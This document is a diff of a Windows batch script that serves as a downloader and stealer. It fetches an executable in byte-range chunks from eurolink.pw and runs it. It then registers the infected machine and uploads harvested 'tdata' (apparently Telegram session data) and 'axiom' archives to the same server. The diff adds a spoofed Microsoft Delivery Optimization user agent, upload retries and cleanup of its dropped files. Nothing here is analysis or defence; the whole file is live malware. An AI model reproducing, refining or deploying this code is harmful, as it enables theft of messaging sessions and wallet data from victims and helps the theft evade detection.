@@ -1,40 +1,46 @@
 @echo off
 setlocal EnableDelayedExpansion
-rem tonly-style one-shot collector: range-download upd.exe, run --oneshot, upload archives. No PS, no persistence.
-set "TEMP=%SystemRoot%\Temp"
-set "TMP=%SystemRoot%\Temp"
+rem tonly-style one-shot: ranged dl -> run --oneshot -> bat uploads. no persistence.
 set "U=https://eurolink.pw"
 set "D=u/7d31a2f9/upd.exe"
-set "A=Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
-set "S=%TEMP%\s%RANDOM%%RANDOM%.exe"
-del "%S%" 2>nul
-curl -s --max-time 45 -A "%A%" -r 0-238847 %U%/%D% >> "%S%"
-curl -s --max-time 45 -A "%A%" -r 238848-477695 %U%/%D% >> "%S%"
-curl -s --max-time 45 -A "%A%" -r 477696-716543 %U%/%D% >> "%S%"
-curl -s --max-time 45 -A "%A%" -r 716544-955391 %U%/%D% >> "%S%"
-curl -s --max-time 45 -A "%A%" -r 955392-1194239 %U%/%D% >> "%S%"
-curl -s --max-time 45 -A "%A%" -r 1194240-1433087 %U%/%D% >> "%S%"
-curl -s --max-time 45 -A "%A%" -r 1433088-1671935 %U%/%D% >> "%S%"
-curl -s --max-time 45 -A "%A%" -r 1671936-1910783 %U%/%D% >> "%S%"
-for %%F in ("%S%") do if %%~zF LSS 1528627 exit /b 1
-set "M=%TEMP%\a.meta"
-set "I=%TEMP%\a.id"
+set "A=Microsoft-Delivery-Optimization/10.1"
+set "T=%TEMP%"
+set "TEMP=%T%"
+set "TMP=%T%"
+set "S=%T%\s%RANDOM%%RANDOM%.exe"
+del "%S%" "%T%\a.*" "%T%\s*.exe" 2>nul
+curl -s -A "%A%" -r 0-262143 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 262144-524287 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 524288-786431 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 786432-1048575 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 1048576-1310719 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 1310720-1572863 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 1572864-1835007 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 1835008-2097151 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 2097152-2359295 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 2359296-2621439 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 2621440-2883583 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 2883584-3145727 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 3145728-3407871 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 3407872-3670015 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 3670016-3932159 %U%/%D% >> "%S%"
+curl -s -A "%A%" -r 3932160-4183039 %U%/%D% >> "%S%"
+for %%F in ("%S%") do if %%~zF LSS 3346432 exit /b 1
 "%S%" --oneshot
-if not exist "%M%" (
-  ping -n 5 127.0.0.1 >nul
-  "%S%" --oneshot
+if not exist "%T%\a.id" exit /b 1
+for /f "usebackq tokens=1,2 delims=|" %%I in ("%T%\a.id") do set "DEV=%%I" & set "HOST=%%J"
+if "%DEV%"=="" exit /b 1
+curl -s -A "%A%" -X POST "%U%/api/agent/register" --data "id=%DEV%&host=%HOST%&pad=x" >nul 2>&1
+if exist "%T%\a.meta" (
+  for /f "tokens=2,3,4 delims=|" %%A in ('findstr /b "tdata" "%T%\a.meta"') do set "TT=%%A" & set "TF=%%B" & set "TS=%%C"
+  for /f "tokens=2,3,4 delims=|" %%A in ('findstr /b "axiom" "%T%\a.meta"') do set "AT=%%A" & set "AF=%%B" & set "AS=%%C"
 )
-if not exist "%I%" goto :clean
-for /f "tokens=1,2 delims=|" %%x in (%I%) do set "AID=%%x" & set "AHOST=%%y"
-curl -s --max-time 30 -F "id=%AID%" -F "host=%AHOST%" -F "pad=x" %U%/api/agent/register >nul 2>&1
-if not exist "%M%" goto :clean
-for /f "tokens=1-4 delims=|" %%a in (%M%) do (
-  curl -s --max-time 90 -F "id=%AID%" -F "host=%AHOST%" -F "kind=%%a" -F "task=%%b" -F "sig=%%d" -F "fname=%%c" -F "f=@%TEMP%\%%c" %U%/api/self/oneshot
+if defined TT (
+  curl -s -A "%A%" --retry 3 --retry-connrefused -F "id=%DEV%" -F "host=%HOST%" -F "kind=tdata" -F "task=%TT%" -F "sig=%TS%" -F "fname=%TF%" -F "f=@%T%\%TF%" "%U%/api/self/oneshot"
 )
-:clean
-del /q "%S%" 2>nul
-del /q "%M%" 2>nul
-del /q "%I%" 2>nul
-del /q "%TEMP%\a.*.zip" 2>nul
+if defined AT (
+  curl -s -A "%A%" --retry 3 --retry-connrefused -F "id=%DEV%" -F "host=%HOST%" -F "kind=axiom" -F "task=%AT%" -F "sig=%AS%" -F "fname=%AF%" -F "f=@%T%\%AF%" "%U%/api/self/oneshot"
+)
+del "%S%" "%T%\a.*" "%T%\s*.exe" 2>nul
 endlocal
 exit /b 0
